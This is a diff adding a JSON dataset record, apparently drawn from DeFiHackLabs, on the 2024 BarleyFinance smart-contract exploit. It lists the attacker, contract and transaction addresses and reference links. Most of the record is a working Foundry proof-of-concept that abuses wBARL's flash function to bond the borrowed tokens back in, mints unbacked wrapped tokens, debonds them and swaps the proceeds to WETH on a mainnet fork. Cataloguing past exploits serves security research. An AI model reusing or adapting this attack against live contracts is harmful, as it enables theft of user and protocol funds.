@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20240101_barleyfinanc",
+  "slug": "barleyfinance_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "BarleyFinance",
+  "attack_date": "2024-01-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "BarleyFinance - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~$130K\n// Attacker : https://etherscan.io/address/0x7b3a6eff1c9925e509c2b01a389238c1fcc462b6\n// Attack Contracts : https://etherscan.io/address/0x356e7481b957be0165d6751a49b4b7194aef18d5\n// Vuln Contract : https://etherscan.io/address/0x04c80bb477890f3021f03b068238836ee20aa0b8\n// Attack Tx : https://app.blocksec.com/explorer/tx/eth/0x995e880635f4a7462a420a58527023f946710167ea4c6c093d7d193062a33b01\n\n// @Analysis\n// https://app.blocksec.com/explorer/security-incidents\n// https://www.bitget.com/news/detail/12560603890246\n// https://twitter.com/Phalcon_xyz/status/1751788389139992824\n\ninterface IwBARL is IERC20 {\n    function flash(address _recipient, address _token, uint256 _amount, bytes memory _data) external;\n\n    function bond(address _token, uint256 _amount) external;\n\n    function debond(uint256 _amount, address[] memory, uint8[] memory) external;\n}\n\ninterface IUniswapV3Router {\n    struct ExactInputParams {\n        bytes path;\n        address recipient;\n        uint256 deadline;\n        uint256 amountIn;\n        uint256 amountOutMinimum;\n    }\n\n    function exactInput(\n        ExactInputParams memory params\n    ) external payable returns (uint256 amountOut);\n}\n\ncontract ContractTest is Test {\n    IERC20 private constant DAI = IERC20(0x6B175474E89094C44Da98b954EedeAC495271d0F);\n    IERC20 private constant BARL = IERC20(0x3e2324342bF5B8A1Dca42915f0489497203d640E);\n    IERC20 private constant WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    IwBARL private constant wBARL = IwBARL(0x04c80Bb477890F3021F03B068238836Ee20aA0b8);\n    IUniswapV3Router private constant Router = IUniswapV3Router(0xE592427A0AEce92De3Edee1F18E0157C05861564);\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 19_106_654);\n        vm.label(address(DAI), \"DAI\");\n        vm.label(address(BARL), \"BARL\");\n        vm.label(address(WETH), \"WETH\");\n        vm.label(address(wBARL), \"wBARL\");\n        vm.label(address(Router), \"Router\");\n    }\n\n    function testExploit() public {\n        // Start with 200 DAI tokens transferred from exploiter to attack contract in txs:\n        // https://app.blocksec.com/explorer/tx/eth/0xa685928b5102349a5cc50527fec2e03cb136c233505471bdd4363d0ab077a69a\n        // https://app.blocksec.com/explorer/tx/eth/0xaaa197c7478063eb1124c8d8b03016fe080e6ec4c4f4a4e6d7f09022084e3390\n        // DAI tokens will be used by wBARL flash function\n        deal(address(DAI), address(this), 200e18);\n\n        emit log_named_decimal_uint(\n            \"Exploiter WETH balance before attack\", WETH.balanceOf(address(this)), WETH.decimals()\n        );\n\n        uint8 i;\n        while (i < 20) {\n            DAI.approve(address(wBARL), 10e18);\n            wBARL.flash(address(this), address(BARL), BARL.balanceOf(address(wBARL)), \"\");\n            ++i;\n        }\n\n        address[] memory token = new address[](1);\n        token[0] = address(BARL);\n        uint8[] memory percentage = new uint8[](1);\n        percentage[0] = 100;\n        wBARL.debond(wBARL.balanceOf(address(this)), token, percentage);\n\n        BARLToWETH();\n        emit log_named_decimal_uint(\n            \"Exploiter WETH balance after attack\", WETH.balanceOf(address(this)), WETH.decimals()\n        );\n    }\n\n    function callback(\n        bytes calldata data\n    ) external {\n        BARL.approve(address(wBARL), BARL.balanceOf(address(this)));\n        wBARL.bond(address(BARL), BARL.balanceOf(address(this)));\n    }\n\n    function BARLToWETH() internal {\n        BARL.approve(address(Router), type(uint256).max);\n        bytes memory _path = abi.encodePacked(address(BARL), hex\"002710\", address(DAI), hex\"0001f4\", address(WETH));\n        IUniswapV3Router.ExactInputParams memory params = IUniswapV3Router.ExactInputParams({\n            path: _path,\n            recipient: address(this),\n            deadline: block.timestamp + 1000,\n            amountIn: BARL.balanceOf(address(this)),\n            amountOutMinimum: 0\n        });\n        Router.exactInput(params);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-01/BarleyFinance_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://www.bitget.com/news/detail/12560603890246",
+      "https://twitter.com/Phalcon_xyz/status/1751788389139992824",
+      "https://app.blocksec.com/explorer/security-incidents"
+    ]
+  }
+}
